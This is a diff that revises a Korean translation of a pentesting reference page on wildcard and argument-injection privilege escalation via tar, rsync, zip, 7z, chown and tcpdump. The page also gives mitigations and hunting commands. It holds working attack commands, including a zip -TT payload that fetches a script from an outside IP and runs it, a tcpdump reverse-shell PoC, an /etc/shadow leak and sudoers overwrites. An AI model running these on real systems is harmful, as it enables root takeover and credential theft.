@@ -1,14 +1,14 @@
-# 와일드카드 추가 기법
+# <span class="translation-source-anchor" id="wildcards-spare-tricks"></span>와일드카드 악용 기법
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> 와일드카드(일명 *glob*) **argument injection**은 권한이 높은 스크립트가 `tar`, `chown`, `rsync`, `zip`, `7z` 등의 Unix 바이너리를 따옴표로 묶지 않은 `*` 같은 와일드카드와 함께 실행할 때 발생합니다.  
-> 셸은 바이너리를 실행하기 **전에** 와일드카드를 확장하므로, 작업 디렉터리에 파일을 만들 수 있는 공격자는 `-`로 시작하는 파일명을 만들어 해당 파일명이 데이터가 아닌 **옵션으로 해석되도록** 할 수 있습니다. 이렇게 임의의 플래그나 명령까지 몰래 끼워 넣을 수 있습니다.<sup>[[6]](#references)</sup>  
-> 이 페이지에서는 2023~2025년의 가장 유용한 기본 기법, 최신 연구 및 최신 탐지 방법을 정리합니다.
+> 와일드카드(일명 *글롭*) **인자 주입**은 권한이 높은 스크립트가 `tar`, `chown`, `rsync`, `zip`, `7z` 등의 유닉스 바이너리를 `*`와 같은 따옴표로 감싸지 않은 와일드카드와 함께 실행할 때 발생합니다.  
+> 셸은 바이너리를 실행하기 **전에** 와일드카드를 확장하므로, 작업 디렉터리에 파일을 만들 수 있는 공격자는 `-`로 시작하는 파일 이름을 만들어 해당 파일이 **데이터가 아닌 옵션으로** 해석되게 할 수 있으며, 임의의 플래그나 명령까지 사실상 끼워 넣을 수 있습니다.<sup>[[6]](#references)</sup>
+> 이 페이지에서는 2023~2025년에 유용한 주요 기법, 최신 연구, 현대적인 탐지 방법을 정리합니다.
 
 ## chown / chmod
 
-와일드카드로 확장되는 옵션처럼 보이는 파일명을 악용해 `--reference` 플래그를 사용하면 **기준 파일의 소유자/그룹 또는 권한 비트를 복사**할 수 있습니다.<sup>[[6]](#references)[[8]](#references)[[9]](#references)</sup>
+와일드카드가 확장될 때 옵션처럼 보이는 파일 이름을 악용해 `--reference` 플래그를 사용하면 **참조 파일에서 소유자/그룹 또는 권한 비트를 복사**할 수 있습니다.<sup>[[6]](#references)[[8]](#references)[[9]](#references)</sup>
 
 ```bash
 # attacker-controlled directory
@@ -17,25 +17,25 @@ chmod 777 -- .drf.php
 touch -- "--reference=.drf.php"   # ← filename becomes an argument
 ```
 
-나중에 root가 다음과 같은 명령을 실행하면:
+이후 root가 다음과 같은 명령을 실행하면:
 
 ```bash
 chown -R alice:alice *.php
 chmod -R 644 *.php
 ```
 
-확장된 `--reference=.drf.php`가 명시된 소유자/모드를 덮어써, 일치하는 파일이 `.drf.php`의 메타데이터를 상속하게 됩니다(위 설정에서는 공격자가 해당 파일에 쓰기도 가능해집니다).<sup>[[6]](#references)</sup>
+확장된 `--reference=.drf.php`가 지정된 소유자/모드를 덮어써, 대상 파일이 `.drf.php`의 메타데이터를 상속하게 됩니다(위와 같이 설정하면 공격자가 해당 파일에 쓸 수 있게 됩니다).<sup>[[6]](#references)</sup>
 
-privileged helper 전체를 검토하세요. `chown` 행만 보지 마세요. 소유권 변경으로 set-user-ID 또는 set-group-ID 비트가 지워질 수 있으며, [POSIX는 privileged case의 동작을 구현 정의로 둡니다](https://pubs.opengroup.org/onlinepubs/9699919799.2013edition/functions/chown.html). 같은 job에서 나중에 실행되는 `chmod`가 앞서 선택된 파일의 해당 비트를 복원해 결과를 바꿀 수 있습니다. 이를 실행 가능한 privilege 경로로 판단하기 전에 실제 명령 순서, 쓰기 가능한 glob 디렉터리, 영향을 받는 파일과 링크의 동작, 최종 소유자와 모드, 그리고 mount가 set-user-ID를 적용하는지 확인하세요. helper를 읽을 수 없으면 이 단계들은 확인할 수 없습니다.
+권한이 높은 헬퍼의 `chown` 행만이 아니라 전체를 검토하세요. 소유권이 변경되면 set-user-ID 또는 set-group-ID 비트가 지워질 수 있습니다. 권한이 높은 경우의 동작은 [POSIX에서 구현에 따라 정의되도록 두고 있습니다](https://pubs.opengroup.org/onlinepubs/9699919799.2013edition/functions/chown.html). 같은 작업에서 이후에 실행되는 `chmod`가 앞서 선택한 파일의 해당 비트를 복원하여 결과를 바꿀 수도 있습니다. 실행 가능한 권한 상승 경로로 판단하기 전에 실제 명령 순서, 쓰기 가능한 글롭 디렉터리, 영향을 받는 파일 및 링크 처리 방식, 결과 소유자와 모드, 마운트가 set-user-ID를 적용하는지 확인하세요. 헬퍼를 읽을 수 없다면 이 단계들은 알 수 없습니다.
 
-*PoC & tool*: [`wildpwn`](https://github.com/localh0t/wildpwn) (결합 공격).<sup>[[7]](#references)</sup>
-자세한 내용은 고전적인 DefenseCode 논문도 참조하세요.<sup>[[6]](#references)</sup>
+*개념 증명 및 도구*: [`wildpwn`](https://github.com/localh0t/wildpwn)(결합 공격).<sup>[[7]](#references)</sup>
+자세한 내용은 고전적인 DefenseCode 논문도 참고하세요.<sup>[[6]](#references)</sup>
 
 ---
 
-## privileged script의 GNU `cp`
+## <span class="translation-source-anchor" id="gnu-cp-in-a-privileged-script"></span>권한이 높은 스크립트에서의 GNU `cp`
 
-낮은 권한의 사용자가 해당 디렉터리에 파일명을 만들 수 있을 때, 호출자가 선택한 작업 디렉터리에서 단순 glob을 사용해 복사하는 root 실행 스크립트를 검토하세요. 예: `cp .version * /etc/app/staged/`. GNU `cp`는 `*`로 확장된 하이픈으로 시작하는 파일명을 옵션으로 해석할 수 있습니다. `--preserve=mode` 옵션은 새 복사본에 원본의 mode 비트를 유지할 수 있고, `--target-directory`는 복사 대상 디렉터리를 바꿀 수 있습니다. 어느 쪽이든 정확한 스크립트 분기, 대상의 상태, 유효 권한, 파일시스템 정책, GNU `cp`의 동작을 확인해야 합니다. sudo 규칙이나 스크립트의 텍스트만으로는 권한 상승이 입증되지 않습니다. 피연산자 앞에 `./`를 붙이거나 `--`로 옵션 파싱을 종료하면 GNU `cp`가 하이픈으로 시작하는 파일명을 옵션으로 해석하는 것을 막을 수 있습니다([GNU Coreutils FAQ](https://www.gnu.org/software/coreutils/faq/coreutils-faq.html), [`cp` 매뉴얼](https://www.gnu.org/software/coreutils/manual/html_node/cp-invocation.html)).
+권한이 낮은 사용자가 해당 디렉터리에 파일 이름을 만들 수 있는 경우, 호출자가 선택한 작업 디렉터리에서 단순 글롭을 사용해 복사하는 root 실행 스크립트를 검토하세요. 예: `cp .version * /etc/app/staged/`. GNU `cp`는 `*`에서 확장된 대시로 시작하는 파일 이름을 옵션으로 해석할 수 있습니다. `--preserve=mode` 옵션은 새 복사본에 원본 모드 비트를 유지할 수 있고, `--target-directory`는 복사 대상 위치를 바꿀 수 있습니다. 두 효과 모두 실제 스크립트 분기, 대상 위치의 상태, 유효 권한, 파일 시스템 정책, GNU `cp`의 동작을 확인해야 합니다. sudo 규칙이나 스크립트의 텍스트만으로 권한 상승이 입증되지는 않습니다. 피연산자 앞에 `./`를 붙이거나 `--`로 옵션 구문 분석을 끝내면 GNU `cp`에서 대시로 시작하는 이름이 옵션으로 해석되는 것을 방지할 수 있습니다([GNU Coreutils FAQ](https://www.gnu.org/software/coreutils/faq/coreutils-faq.html), [`cp` 설명서](https://www.gnu.org/software/coreutils/manual/html_node/cp-invocation.html)).
 
 ---
 
@@ -43,7 +43,7 @@ privileged helper 전체를 검토하세요. `chown` 행만 보지 마세요. �
 
 ### GNU tar
 
-GNU tar의 **checkpoint** 기능과 checkpoint actions를 악용해 임의 명령을 실행합니다.<sup>[[10]](#references)</sup>
+GNU tar의 **체크포인트** 기능과 체크포인트 동작을 악용해 임의의 명령을 실행합니다.<sup>[[10]](#references)</sup>
 
 ```bash
 # attacker-controlled directory
@@ -53,30 +53,30 @@ touch -- "--checkpoint=1"
 touch -- "--checkpoint-action=exec=sh shell.sh"
 ```
 
-Once root가 예를 들어 `tar -czf /root/backup.tgz *`를 실행하면 `shell.sh`가 root 권한으로 실행됩니다.<sup>[[10]](#references)</sup>
+root가 예를 들어 `tar -czf /root/backup.tgz *`를 실행하면 `shell.sh`가 root 권한으로 실행됩니다.<sup>[[10]](#references)</sup>
 
-### bsdtar / macOS compressor override 관련 주의사항
+### <span class="translation-source-anchor" id="bsdtar--macos-compressor-override-caveat"></span>bsdtar / macOS 압축기 재정의 시 주의사항
 
-최근 macOS의 기본 `tar`(`libarchive` 기반)는 GNU tar의 `--checkpoint` 인터페이스를 제공하지 않지만, bsdtar는 외부 compressor를 선택하는 **--use-compress-program**을 문서화하고 있습니다.<sup>[[11]](#references)</sup>
+최근 macOS의 기본 `tar`(`libarchive` 기반)는 GNU tar의 `--checkpoint` 인터페이스를 *제공하지 않지만* , bsdtar 문서에는 외부 압축기를 선택하는 **--use-compress-program** 옵션이 나와 있습니다.<sup>[[11]](#references)</sup>
 
 ```bash
 # macOS example
 touch -- "--use-compress-program=sh"
 ```
-권한이 상승된 스크립트에서 `tar -cf backup.tar *`를 실행하면, victim의 `PATH`를 통해 `sh`가 선택되고 bsdtar가 이를 compressor로 시작합니다.<sup>[[11]](#references)</sup> 이는 option injection을 입증하지만, 이것만으로 신뢰할 수 있는 arbitrary-command primitive가 되는 것은 아닙니다. 와일드카드로 생성된 파일명에는 `/`를 포함할 수 없고, bsdtar는 공격자가 선택한 셸 명령이 아니라 archive 데이터를 전달합니다. 코드를 실행하려면 추가로 `PATH`를 통해 해석되는 제어 가능한 실행 파일이나, 유용한 프로그램을 지정할 수 있는 다른 인자 채널이 필요합니다.
+권한이 높은 스크립트가 `tar -cf backup.tar *`를 실행하면, 피해자의 `PATH`를 통해 `sh`가 선택되고 bsdtar는 이를 압축기로 실행합니다.<sup>[[11]](#references)</sup> 이는 옵션 삽입을 입증하지만, 그 자체만으로는 안정적으로 임의 명령을 실행할 수 있는 수단은 아닙니다. 와일드카드로 만들어진 파일명에는 `/`를 포함할 수 없고, bsdtar가 전달하는 것은 공격자가 선택한 셸 명령이 아니라 아카이브 데이터이기 때문입니다. 코드를 실행하려면 `PATH`를 통해 확인되는 제어 가능한 실행 파일이나, 유용한 프로그램을 지정할 수 있는 다른 인자 채널도 필요합니다.
 
 ---
 
 ## rsync
 
-`rsync`에서는 `-e` 및 `--rsync-path` 같은 명령줄 플래그를 통해 원격 셸이나 원격 바이너리를 재정의할 수 있습니다.<sup>[[12]](#references)</sup>
+`rsync`에서는 `-e` 및 `--rsync-path`와 같은 명령줄 플래그로 원격 셸이나 원격 바이너리를 재정의할 수 있습니다.<sup>[[12]](#references)</sup>
 
 ```bash
 # attacker-controlled directory
 touch -- "-e sh shell.sh"        # -e <cmd> => use <cmd> instead of ssh
 ```
 
-root가 나중에 `rsync -az * backup:/srv/`로 디렉터리를 아카이브하면, 주입한 flag를 통해 remote-shell 메커니즘으로 shell을 실행할 수 있습니다.<sup>[[7]](#references)[[12]](#references)</sup>
+나중에 root가 `rsync -az * backup:/srv/`로 디렉터리를 보관하면, 삽입된 플래그가 원격 셸 메커니즘을 통해 셸을 실행할 수 있습니다.<sup>[[7]](#references)[[12]](#references)</sup>
 
 *PoC*: [`wildpwn`](https://github.com/localh0t/wildpwn) (`rsync` 모드).
 
@@ -84,7 +84,7 @@ root가 나중에 `rsync -az * backup:/srv/`로 디렉터리를 아카이브하�
 
 ## 7-Zip / 7z / 7za
 
-권한이 있는 script가 option parsing을 막기 위해 wildcard 앞에 `--`를 *방어적으로* 붙이더라도, 7-Zip CLI는 파일명 앞에 `@`를 붙여 **file list files**를 사용할 수 있습니다. 여기에 symlink를 결합하면 *임의 파일을 exfiltrate*할 수 있습니다.<sup>[[13]](#references)</sup>
+권한이 높은 스크립트가 와일드카드 앞에 `--`를 붙여 *방어적으로* 처리하더라도(옵션 파싱을 막기 위해), 7-Zip CLI는 파일명 앞에 `@`를 붙이는 **파일 목록 파일**을 지원합니다. 여기에 심볼릭 링크를 결합하면 *임의의 파일을 외부로 유출*할 수 있습니다.<sup>[[13]](#references)</sup>
 
 ```bash
 # directory writable by low-priv user
@@ -99,17 +99,17 @@ root가 다음과 같은 명령을 실행하면:
 7za a /backup/`date +%F`.7z -t7z -snl -- *
 ```
 
-7-Zip은 `root.txt` (→ `/etc/shadow`)를 파일 목록으로 읽으려 시도하고, 실패하면서 **내용을 stderr에 출력합니다**.<sup>[[13]](#references)</sup>
+7-Zip은 `root.txt`(→ `/etc/shadow`)를 파일 목록으로 읽으려다 중단되며, **내용을 stderr에 출력합니다**.<sup>[[13]](#references)</sup>
 
-이는 `-- *`를 사용해도 우회되지 않습니다. 7-Zip CLI는 일반 파일 이름과 `@listfiles`를 모두 위치 인수로 명시적으로 허용하므로, `@root.txt`와 같은 리터럴 파일 이름도 여전히 특별하게 처리됩니다.<sup>[[13]](#references)</sup>
+7-Zip CLI는 일반 파일명과 `@listfiles`를 모두 위치 인자로 명시적으로 허용하므로, `@root.txt` 같은 문자 그대로의 파일명도 특별하게 처리됩니다. 따라서 이는 `-- *`를 사용해도 막히지 않습니다.<sup>[[13]](#references)</sup>
 
 ---
 
 ## zip
 
-애플리케이션이 사용자 제어 파일 이름을 `zip`에 전달할 때(와일드카드를 사용하거나 `--` 없이 이름을 열거하는 경우), 매우 실용적인 primitive 두 가지를 사용할 수 있습니다.<sup>[[2]](#references)[[3]](#references)</sup>
+애플리케이션이 사용자가 제어하는 파일명을 `zip`에 전달할 때(와일드카드를 사용하거나 `--` 없이 이름을 나열하는 경우), 매우 실용적인 공격 수단 두 가지가 있습니다.<sup>[[2]](#references)[[3]](#references)</sup>
 
-- 테스트 hook을 통한 RCE: `-T`는 “test archive”를 활성화하고, `-TT <cmd>`는 tester를 임의의 프로그램으로 대체합니다(긴 형식: `--unzip-command <cmd>`). `-`로 시작하는 파일 이름을 삽입할 수 있다면, short-option 파싱이 작동하도록 각 플래그를 서로 다른 파일 이름으로 나누세요.<sup>[[2]](#references)[[3]](#references)</sup>
+- 테스트 훅을 통한 RCE: `-T`는 “아카이브 테스트”를 활성화하고 `-TT <cmd>` 테스터를 임의의 프로그램으로 바꿉니다(긴 형식: `--unzip-command <cmd>`). `-`로 시작하는 파일명을 삽입할 수 있다면, 짧은 옵션 파싱이 작동하도록 플래그를 서로 다른 파일명으로 나누세요.<sup>[[2]](#references)[[3]](#references)</sup>
 
 ```bash
 # Attacker-controlled filenames (e.g., in an upload directory)
@@ -120,10 +120,10 @@ root가 다음과 같은 명령을 실행하면:
 # zip will execute: wget 10.10.14.17 -O s.sh; bash s.sh; echo x
 ```
 
-메모
-- `'-T -TT <cmd>'`처럼 단일 파일 이름을 사용하지 마세요. 짧은 옵션은 문자별로 파싱되므로 실패합니다. 표시된 대로 별도의 토큰을 사용하세요.<sup>[[3]](#references)</sup>
-- 앱이 파일 이름에서 슬래시를 제거한다면, 기본 경로 `/index.html`을 사용하는 베어 호스트/IP에서 가져와 `-O`로 로컬에 저장한 다음 실행하세요.<sup>[[3]](#references)</sup>
-- 토큰이 어떻게 처리되는지 확인하려면 `-sc`(처리된 argv 표시) 또는 `-h2`(추가 도움말)를 사용해 파싱을 디버깅할 수 있습니다.<sup>[[3]](#references)</sup>
+참고
+- `'-T -TT <cmd>'`처럼 파일명 하나만 사용하지 마세요. 짧은 옵션은 문자 단위로 파싱되므로 실패합니다. 표시된 대로 토큰을 분리해 사용하세요.<sup>[[3]](#references)</sup>
+- 애플리케이션이 파일명에서 슬래시를 제거한다면, 베어 호스트/IP에서 가져오고(기본 경로 `/index.html`) `-O`로 로컬에 저장한 다음 실행하세요.<sup>[[3]](#references)</sup>
+- `-sc`(처리된 argv 표시) 또는 `-h2`(추가 도움말)로 파싱을 디버깅하면 토큰이 어떻게 처리되는지 파악할 수 있습니다.<sup>[[3]](#references)</sup>
 
 예시(zip 3.0의 로컬 동작).<sup>[[3]](#references)</sup>
 
@@ -132,33 +132,33 @@ zip test.zip -T '-TT wget 10.10.14.17/shell.sh' test.pcap    # fails to parse
 zip test.zip -T '-TT wget 10.10.14.17 -O s.sh; bash s.sh' test.pcap  # runs wget + bash
 ```
 
-- Data exfil/leak: 웹 계층에서 `zip`의 stdout/stderr를 그대로 출력하는 경우(naive wrapper에서 흔함), `--help` 같은 injected flag나 잘못된 옵션으로 인한 오류가 HTTP 응답에 표시됩니다. 이를 통해 command-line injection을 확인하고 payload를 조정하는 데 도움이 됩니다.<sup>[[3]](#references)</sup>
+- 데이터 유출: 웹 계층이 `zip`의 stdout/stderr를 그대로 표시한다면(단순한 래퍼에서 흔함), `--help` 같은 삽입된 플래그나 잘못된 옵션으로 인한 오류가 HTTP 응답에 나타납니다. 이를 통해 명령줄 삽입을 확인하고 페이로드를 조정할 수 있습니다.<sup>[[3]](#references)</sup>
 
 ---
 
-## 추가 option-injection 후보
+## <span class="translation-source-anchor" id="additional-option-injection-candidates"></span>추가 옵션 주입 후보
 
-권한이 있는 wrapper가 writable directory를 wildcard로 확장하는 경우, 문서화된 다음 option hook을 확인해 볼 만합니다.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
+권한이 높은 래퍼가 와일드카드로 쓰기 가능한 디렉터리를 확장하는 경우, 문서화된 다음 옵션 후크를 확인해 볼 만합니다.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
 
-| Binary | 악용할 Flag | 효과 |
+| 바이너리 | 악용할 플래그 | 효과 |
 | --- | --- | --- |
-| `flock` | `-c <cmd>` | 명령 문자열을 shell에 전달 |
-| `git`   | `-c core.sshCommand=<cmd>` | Git fetch/push 시 SSH 대신 `<cmd>` 사용 |
-| `scp`   | `-S <program>` | 대체 SSH 호환 연결 프로그램 사용 |
+| `flock` | `-c <cmd>` | 셸에 명령 문자열 전달 |
+| `git`   | `-c core.sshCommand=<cmd>` | Git 가져오기/푸시에 SSH 대신 `<cmd>` 사용 |
+| `scp`   | `-S <program>` | SSH 호환 대체 연결 프로그램 사용 |
 
-이러한 primitive는 고전적인 *tar/rsync/zip* 외에도 유용하게 확인할 수 있습니다.
+이러한 기본 기능은 *tar/rsync/zip*의 고전적인 사례 외에도 유용하게 점검할 수 있습니다.
 
 ---
 
-## 취약한 wrapper와 job 찾기
+## <span class="translation-source-anchor" id="hunting-vulnerable-wrappers-and-jobs"></span>취약한 래퍼와 작업 찾기
 
-최근 사례 연구와 탐지 지침에 따르면 wildcard/argv injection은 더 이상 **cron + tar** 문제에만 국한되지 않습니다.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup> 같은 종류의 버그가 다음 환경에서도 계속 발견됩니다.
+최근 사례 연구와 탐지 지침에 따르면 와일드카드/argv 주입은 더 이상 **cron + tar** 문제에만 국한되지 않습니다.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup> 같은 유형의 버그가 계속해서 다음과 같은 곳에서 발견됩니다:
 
-- 공격자가 제어하는 upload directory에서 "download everything as zip/tar" 기능을 제공하는 웹 기능
-- 공격자가 제어하는 filename/filter 필드를 받는 **tcpdump** wrapper를 노출하는 vendor/appliance debug shell
-- writable directory에서 `tar`, `rsync`, `7z`, `zip`, `chown` 또는 `chmod`를 실행하는 backup 또는 rotation job
+- 공격자가 제어하는 업로드 디렉터리에서 "모든 항목을 zip/tar로 다운로드"하는 웹 기능
+- 공격자가 제어하는 파일 이름/필터 필드를 가진 **tcpdump** 래퍼를 노출하는 공급업체/어플라이언스 디버그 셸
+- 쓰기 가능한 디렉터리에서 `tar`, `rsync`, `7z`, `zip`, `chown` 또는 `chmod`를 호출하는 백업 또는 순환 작업
 
-유용한 triage 명령(`pspy` 호출에는 문서화된 process/file-event 및 interval flag가 사용됩니다).<sup>[[14]](#references)</sup>
+유용한 초기 분류 명령(`pspy` 호출에는 문서화된 프로세스/파일 이벤트 및 간격 플래그가 사용됩니다).<sup>[[14]](#references)</sup>
 
 ```bash
 # Hunt for interesting binaries fed with globs or positional user data
@@ -176,22 +176,22 @@ rg -n 'tcpdump|zip|tar|rsync' /etc/sudoers /etc/sudoers.d 2>/dev/null
 
 빠른 휴리스틱:
 
-- `-- *`는 많은 GNU 도구에 효과적인 해결책이지만, `@listfiles`는 별도로 파싱되므로 `7z`/`7za`에는 **효과가 없습니다**.<sup>[[13]](#references)</sup>
-- `zip`의 경우, 사용자 제어 파일 이름을 직접 나열하는 래퍼를 찾아보세요. 셸 glob이 없어도 짧은 옵션 분리(`-T` + `-TT <cmd>`)는 여전히 작동합니다.<sup>[[2]](#references)[[3]](#references)</sup>
-- `tcpdump`의 경우, **출력 파일 이름**, **rotation 설정** 또는 **capture-file replay** 인수를 제어할 수 있게 해주는 래퍼를 특히 주의 깊게 살펴보세요.<sup>[[18]](#references)</sup>
+- `-- *`는 여러 GNU 도구에 좋은 해결책이지만, `7z`/`7za`에는 **적용되지 않습니다** . `@listfiles`는 별도로 파싱되기 때문입니다.<sup>[[13]](#references)</sup>
+- `zip`의 경우 사용자 제어 파일 이름을 직접 열거하는 래퍼를 살펴보세요. 셸 와일드카드 확장이 없어도 짧은 옵션 분리(`-T` + `-TT <cmd>`)는 여전히 작동합니다.<sup>[[2]](#references)[[3]](#references)</sup>
+- `tcpdump`의 경우 **출력 파일 이름**, **순환 설정** 또는 **캡처 파일 재생** 인수를 제어할 수 있는 래퍼를 특히 주의 깊게 살펴보세요.<sup>[[18]](#references)</sup>
 
 ---
 
-## tcpdump rotation hooks (-G/-W/-z): 래퍼의 argv injection을 통한 RCE
+## <span class="translation-source-anchor" id="tcpdump-rotation-hooks--g-w-z-rce-via-argv-injection-in-wrappers"></span>tcpdump 순환 후크(-G/-W/-z): 래퍼의 argv 주입을 통한 RCE
 
-제한된 셸이나 벤더 래퍼가 사용자 제어 필드(예: "file name" 매개변수)를 엄격한 quoting/검증 없이 연결해 `tcpdump` 명령줄을 구성하면, 추가 `tcpdump` 플래그를 끼워 넣을 수 있습니다. `-G`(시간 기반 rotation), `-W`(파일 개수 제한), `-z <cmd>`(rotation 후 실행할 명령)를 함께 사용하면 `tcpdump`를 실행하는 사용자 권한으로 임의 명령을 실행할 수 있습니다(어플라이언스에서는 흔히 root).<sup>[[1]](#references)[[4]](#references)[[18]](#references)</sup>
+제한된 셸이나 공급업체 래퍼가 "파일 이름" 매개변수 등의 사용자 제어 필드를 엄격한 따옴표 처리나 검증 없이 이어 붙여 `tcpdump` 명령줄을 구성하면, 추가 `tcpdump` 플래그를 몰래 끼워 넣을 수 있습니다. `-G`(시간 기반 순환), `-W`(파일 수 제한), `-z <cmd>`(순환 후 실행 명령)를 조합하면 tcpdump를 실행하는 사용자(어플라이언스에서는 흔히 root) 권한으로 임의의 명령을 실행할 수 있습니다.<sup>[[1]](#references)[[4]](#references)[[18]](#references)</sup>
 
-전제 조건:
+Preconditions:
 
-- `tcpdump`에 전달되는 `argv`를 제어할 수 있어야 합니다(예: `/debug/tcpdump --filter=... --file-name=<HERE>`와 같은 래퍼를 통해).<sup>[[4]](#references)[[18]](#references)</sup>
-- 래퍼가 파일 이름 필드의 공백이나 `-`로 시작하는 토큰을 정화하지 않아야 합니다.<sup>[[4]](#references)</sup>
+- `tcpdump`에 전달되는 `argv`를 조작할 수 있습니다(예: `/debug/tcpdump --filter=... --file-name=<HERE>`와 같은 래퍼를 통해).<sup>[[4]](#references)[[18]](#references)</sup>
+- 래퍼는 파일 이름 필드의 공백이나 `-`로 시작하는 토큰을 정제하지 않습니다.<sup>[[4]](#references)</sup>
 
-전형적인 PoC(쓰기 가능한 경로의 reverse shell 스크립트를 실행합니다).<sup>[[4]](#references)[[18]](#references)</sup>
+클래식 PoC(쓰기 가능한 경로에서 리버스 셸 스크립트를 실행).<sup>[[4]](#references)[[18]](#references)</sup>
 
 ```sh
 # Reverse shell payload saved on the device (e.g., USB, tmpfs)
@@ -211,32 +211,32 @@ nc -6 -lvnp 4444 &
 printf x | nc -u -6 [victim_ipv6] 1234
 ```
 
-세부 정보:
+Details:
 
-- `-G 1`은 매초 파일을 교체하고, `-W 1`은 파일이 한 번 교체된 후 중지합니다. 교체 전에 캡처 대상 패킷이 하나 이상 들어와야 합니다.<sup>[[18]](#references)</sup>
-- `-z <cmd>`는 파일이 교체될 때마다 한 번씩 post-rotate 명령을 실행하고, 닫힌 savefile 경로를 인수로 전달합니다. 스크립트/인터프리터의 인수 처리가 payload와 일치하는지 확인하세요.<sup>[[18]](#references)</sup>
+- `-G 1`은 매초 순환하고, `-W 1`은 순환된 파일 하나만 만든 뒤 중지합니다. 순환 전에 캡처에 일치하는 패킷이 들어와야 합니다.<sup>[[18]](#references)</sup>
+- `-z <cmd>`는 순환할 때마다 사후 순환 명령을 한 번 실행하고 닫힌 저장 파일 경로를 인수로 전달합니다. 스크립트/인터프리터의 인수 처리가 페이로드와 일치하는지 확인하세요.<sup>[[18]](#references)</sup>
 
-이동식 미디어를 사용하지 않는 변형:
+이동식 미디어가 필요 없는 변형:
 
-- 파일을 쓸 수 있는 다른 primitive(예: 출력 리디렉션을 허용하는 별도의 command wrapper)가 있다면, 알려진 경로에 스크립트를 저장한 뒤 `-z /path/script.sh`를 실행하세요. 필요한 경우 스크립트에서 직접 `/bin/sh`를 호출하세요.<sup>[[18]](#references)</sup>
-- vendor wrapper에서 교체되는 경로를 지정할 수 있다면, savefile 인수를 해석하는 post-rotate 명령과 함께 경로 제어 기능을 점검하세요. 경로 제어만으로는 파일 내용이 실행되지 않습니다.<sup>[[18]](#references)</sup>
+- 파일을 쓰는 다른 원시 기능(예: 출력을 리디렉션할 수 있는 별도의 명령 래퍼)이 있다면, 알려진 경로에 스크립트를 저장하고 `-z /path/script.sh`를 실행하세요. 필요한 경우 스크립트가 직접 `/bin/sh`를 호출하도록 하세요.<sup>[[18]](#references)</sup>
+- 공급업체 래퍼에서 순환 후 경로를 지정할 수 있는 경우, 저장 파일 인수를 해석하는 사후 순환 명령과 함께 경로 제어 기능을 점검하세요. 경로 제어만으로는 파일 내용이 실행되지 않습니다.<sup>[[18]](#references)</sup>
 
 ---
 
-## sudoers: 와일드카드/추가 인수를 사용하는 tcpdump → 임의 파일 쓰기/읽기 및 root 권한
+## <span class="translation-source-anchor" id="sudoers-tcpdump-with-wildcardsadditional-args--arbitrary-writeread-and-root"></span>sudoers: 와일드카드/추가 인수가 포함된 tcpdump → 임의 쓰기/읽기 및 루트 권한
 
-sudoers의 안티패턴 예시:<sup>[[3]](#references)</sup>
+sudoers 규칙의 잘못된 예:<sup>[[3]](#references)</sup>
 
 ```text
 (ALL : ALL) NOPASSWD: /usr/bin/tcpdump -c10 -w/var/cache/captures/*/<GUID-PATTERN> -F/var/cache/captures/filter.<GUID-PATTERN>
 ```
 
-규칙은 tcpdump의 문서화된 파서에서 사용할 수 있는 몇 가지 선택지를 남깁니다:<sup>[[3]](#references)[[18]](#references)</sup>
-- `*` glob과 허용적인 패턴은 첫 번째 `-w` 인자에만 제약을 둡니다. `tcpdump`는 여러 `-w` 옵션을 허용하며, 마지막 옵션이 적용됩니다.<sup>[[3]](#references)[[18]](#references)</sup>
-- 규칙은 다른 옵션을 제한하지 않으므로 `-Z`, `-r`, `-V` 등을 사용할 수 있습니다.<sup>[[3]](#references)[[18]](#references)</sup>
+이 규칙에서는 tcpdump의 문서화된 파서에서 사용할 수 있는 여러 옵션이 허용됩니다.<sup>[[3]](#references)[[18]](#references)</sup>
+- `*` 글로브와 느슨한 패턴은 첫 번째 `-w` 인수만 제한합니다. `tcpdump`는 여러 `-w` 옵션을 허용하며, 마지막 옵션이 적용됩니다.<sup>[[3]](#references)[[18]](#references)</sup>
+- 이 규칙은 다른 옵션을 고정하지 않으므로 `-Z`, `-r`, `-V` 등을 사용할 수 있습니다.<sup>[[3]](#references)[[18]](#references)</sup>
 
-관련 프리미티브는 아래에 문서화되어 있습니다.<sup>[[3]](#references)[[18]](#references)</sup>
-- 두 번째 `-w`로 대상 경로를 덮어씁니다(첫 번째 옵션은 sudoers 조건만 충족).<sup>[[3]](#references)[[18]](#references)</sup>
+관련 원시 기능은 아래에 설명되어 있습니다.<sup>[[3]](#references)[[18]](#references)</sup>
+- 두 번째 `-w`로 대상 경로를 재정의합니다(첫 번째는 sudoers 조건만 충족).<sup>[[3]](#references)[[18]](#references)</sup>
 
 ```bash
 sudo tcpdump -c10 -w/var/cache/captures/a/ \
@@ -244,7 +244,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- 첫 번째 `-w` 내부의 Path traversal을 통해 제한된 트리에서 벗어납니다.<sup>[[3]](#references)</sup>
+- 첫 번째 `-w`에 경로 순회를 포함해 제한된 트리에서 벗어납니다.<sup>[[3]](#references)</sup>
 
 ```bash
 sudo tcpdump -c10 \
@@ -252,7 +252,7 @@ sudo tcpdump -c10 \
   -F/var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- `-Z root`로 출력 파일의 소유자를 강제합니다(어디서든 root 소유 파일을 생성).<sup>[[3]](#references)[[18]](#references)</sup>
+- `-Z root`로 출력 파일의 소유자를 강제로 지정합니다(어디서든 루트 소유 파일을 생성).<sup>[[3]](#references)[[18]](#references)</sup>
 
 ```bash
 sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
@@ -260,10 +260,10 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- `-r`을 통해 조작된 PCAP을 재생하여 임의 콘텐츠 쓰기(예: sudoers 항목 추가).<sup>[[3]](#references)[[18]](#references)</sup>
+- `-r`을 통해 조작된 PCAP을 재생하여 임의의 내용을 씁니다(예: sudoers 행 추가).<sup>[[3]](#references)[[18]](#references)</sup>
 
 <details>
-<summary>정확한 ASCII 페이로드가 포함된 PCAP을 생성하고 root 권한으로 기록</summary>
